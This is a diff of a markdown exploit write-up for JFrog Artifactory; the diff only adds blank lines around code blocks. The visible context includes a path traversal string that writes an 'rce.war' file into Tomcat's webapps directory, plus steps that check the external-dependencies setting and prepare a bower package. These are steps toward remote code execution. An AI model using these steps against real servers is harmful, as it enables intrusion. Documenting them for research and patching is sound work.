@@ -22,9 +22,11 @@ Authorization: Basic <base64_credentials>
 ```
 
 Confirm rewrite setting:
+
 ```
 GET /artifactory/api/repositories/<repo-key> HTTP/1.1
 ```
+
 Look for `"externalDependenciesEnabled": true`.
 
 ### Step 2: Determine Tomcat webapps Path
@@ -32,6 +34,7 @@ Look for `"externalDependenciesEnabled": true`.
 Default: `/opt/jfrog/artifactory/app/artifactory/tomcat/webapps/`
 
 Traversal sequence from temp dir:
+
 ```
 ../../../../../../../../../../../../../opt/jfrog/artifactory/app/artifactory/tomcat/webapps/rce.war
 ```
@@ -71,6 +74,7 @@ tf.close()
 ```
 
 `bower.json` must reference at least one external dependency:
+
 ```json
 {
   "name": "test-package",
